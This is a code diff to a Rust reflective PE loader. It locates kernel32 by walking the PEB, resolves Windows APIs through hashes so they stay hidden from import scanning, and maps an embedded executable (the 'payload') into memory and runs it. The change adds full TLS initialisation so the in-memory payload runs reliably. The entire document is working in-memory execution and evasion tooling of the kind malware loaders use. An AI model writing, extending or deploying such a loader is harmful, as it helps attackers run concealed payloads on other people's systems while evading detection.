@@ -18,9 +18,9 @@
 use crate::api_hash::{
     get_proc_by_hash,
     FnVirtualAlloc, FnVirtualProtect, FnLoadLibraryA,
-    FnGetProcAddress, FnCreateThread, FnExitThread,
+    FnGetProcAddress, FnExitThread, FnTlsAlloc, FnTlsSetValue,
     HASH_VIRTUAL_ALLOC, HASH_VIRTUAL_PROTECT, HASH_LOAD_LIBRARY_A,
-    HASH_GET_PROC_ADDRESS, HASH_CREATE_THREAD, HASH_EXIT_THREAD,
+    HASH_GET_PROC_ADDRESS, HASH_EXIT_THREAD, HASH_TLS_ALLOC, HASH_TLS_SET_VALUE,
 };
 use crate::peb_walk::find_kernel32;
 
@@ -107,12 +107,13 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     let vp  = core::mem::transmute::<_, FnVirtualProtect>(get_proc_by_hash(k32, HASH_VIRTUAL_PROTECT));
     let lla = core::mem::transmute::<_, FnLoadLibraryA  >(get_proc_by_hash(k32, HASH_LOAD_LIBRARY_A));
     let gpa = core::mem::transmute::<_, FnGetProcAddress>(get_proc_by_hash(k32, HASH_GET_PROC_ADDRESS));
-    let ct  = core::mem::transmute::<_, FnCreateThread  >(get_proc_by_hash(k32, HASH_CREATE_THREAD));
     let et  = core::mem::transmute::<_, FnExitThread    >(get_proc_by_hash(k32, HASH_EXIT_THREAD));
+    let ta  = core::mem::transmute::<_, FnTlsAlloc      >(get_proc_by_hash(k32, HASH_TLS_ALLOC));
+    let tsv = core::mem::transmute::<_, FnTlsSetValue   >(get_proc_by_hash(k32, HASH_TLS_SET_VALUE));
 
     // Check all resolved (non-null = cast result non-zero)
     if (va  as usize) == 0 || (vp  as usize) == 0 || (lla as usize) == 0
-    || (gpa as usize) == 0 || (ct  as usize) == 0
+    || (gpa as usize) == 0 || (ta  as usize) == 0 || (tsv as usize) == 0
     { return; }
 
     // ── Step 3: Parse key PE fields ───────────────────────────────────────────
@@ -162,11 +163,24 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     // ── Step 8: Set section permissions ──────────────────────────────────────
     set_section_permissions(alloc, first_section, num_sections, vp);
 
-    // ── Step 9: Spawn PE entry point in a new thread ─────────────────────────
+    // ── Step 9: Initialise TLS, then run PE entry point in this thread ───────
+    //
+    // The PE (compiled x86_64-pc-windows-gnu) has a TLS directory.  The OS PE
+    // loader normally handles it: allocates a TLS slot, writes the index into
+    // the PE's TLS index pointer, copies the TLS template, and calls the TLS
+    // callbacks with DLL_PROCESS_ATTACH before the entry point runs.
+    // We must replicate that here; without it the first thread-local access
+    // (rand, stdlib internals, etc.) reads a stale or zero TLS index and
+    // crashes the thread before main() is ever reached.
+    //
+    // We call the OEP directly in this loader thread (rather than spawning a
+    // new one) so TLS is already set up for the thread that runs the payload.
+    init_tls(alloc, opt, va, ta, tsv);
+
     let oep: unsafe extern "system" fn(*mut u8) -> u32 =
         core::mem::transmute(alloc.add(entry_rva));
 
-    ct(core::ptr::null_mut(), 0, oep, core::ptr::null_mut(), 0, core::ptr::null_mut());
+    oep(core::ptr::null_mut());
 
     // ── Step 10: Exit this loader thread cleanly ─────────────────────────────
     if (et as usize) != 0 {
@@ -305,5 +319,81 @@ unsafe fn set_section_permissions(
         vp(alloc.add(virt_va), virt_size, prot, &mut old_prot);
 
         i += 1;
+    }
+}
+
+// ── TLS initialisation ────────────────────────────────────────────────────────
+//
+// Replicates what the OS PE loader does with IMAGE_TLS_DIRECTORY64 before
+// calling the entry point:
+//   1. TlsAlloc() → slot index
+//   2. Write slot index to *AddressOfIndex  (in the loaded image)
+//   3. Allocate per-thread TLS data buffer, copy TLS template bytes into it
+//   4. TlsSetValue(slot, buffer)  — register buffer for the current thread
+//   5. Call each TLS callback with (alloc, DLL_PROCESS_ATTACH, NULL)
+//
+// Must run in the same thread that will execute the PE entry point.
+unsafe fn init_tls(
+    alloc: *mut  u8,
+    opt:   *const u8,
+    va:    FnVirtualAlloc,
+    ta:    FnTlsAlloc,
+    tsv:   FnTlsSetValue,
+) {
+    // DataDirectory[9] = TLS directory
+    let tls_rva  = (opt.add(112 + 9 * 8)     as *const u32).read_unaligned();
+    let tls_size = (opt.add(112 + 9 * 8 + 4) as *const u32).read_unaligned();
+    if tls_rva == 0 || tls_size == 0 { return; }
+
+    // IMAGE_TLS_DIRECTORY64 layout (all VA fields are already relocated):
+    //   +0   StartAddressOfRawData  u64  — start of TLS template data
+    //   +8   EndAddressOfRawData    u64  — end of TLS template data
+    //   +16  AddressOfIndex         u64  — VA of the TLS slot-index DWORD
+    //   +24  AddressOfCallBacks     u64  — VA of null-terminated callback array
+    //   +32  SizeOfZeroFill         u32
+    //   +36  Characteristics        u32
+    let tls_dir   = alloc.add(tls_rva as usize);
+    let raw_start = (tls_dir.add( 0) as *const u64).read_unaligned();
+    let raw_end   = (tls_dir.add( 8) as *const u64).read_unaligned();
+    let addr_idx  = (tls_dir.add(16) as *const u64).read_unaligned();
+    let addr_cbs  = (tls_dir.add(24) as *const u64).read_unaligned();
+    let zero_fill = (tls_dir.add(32) as *const u32).read_unaligned();
+
+    // Allocate a TLS slot and publish the index into the PE's index pointer.
+    let slot = ta();
+    const TLS_OUT_OF_INDEXES: u32 = 0xFFFF_FFFF;
+    if slot == TLS_OUT_OF_INDEXES { return; }
+    if addr_idx != 0 {
+        (addr_idx as *mut u32).write_unaligned(slot);
+    }
+
+    // Build the per-thread TLS data buffer (template + zero-fill).
+    let raw_size = raw_end.wrapping_sub(raw_start) as usize;
+    let buf_size = raw_size + zero_fill as usize;
+    if buf_size > 0 {
+        let tls_buf = va(
+            core::ptr::null_mut(), buf_size,
+            MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE,
+        );
+        if !tls_buf.is_null() {
+            if raw_size > 0 {
+                raw_copy(tls_buf, raw_start as *const u8, raw_size);
+            }
+            // Bytes beyond raw_size are already zeroed by VirtualAlloc.
+            tsv(slot, tls_buf);
+        }
+    }
+
+    // Call TLS callbacks with DLL_PROCESS_ATTACH (reason = 1).
+    if addr_cbs != 0 {
+        let mut cb_ptr = addr_cbs as *const u64;
+        loop {
+            let cb_va = cb_ptr.read_unaligned();
+            if cb_va == 0 { break; }
+            let cb: unsafe extern "system" fn(*mut u8, u32, *mut u8) =
+                core::mem::transmute(cb_va);
+            cb(alloc, 1 /* DLL_PROCESS_ATTACH */, core::ptr::null_mut());
+            cb_ptr = cb_ptr.add(1);
+        }
     }
 }
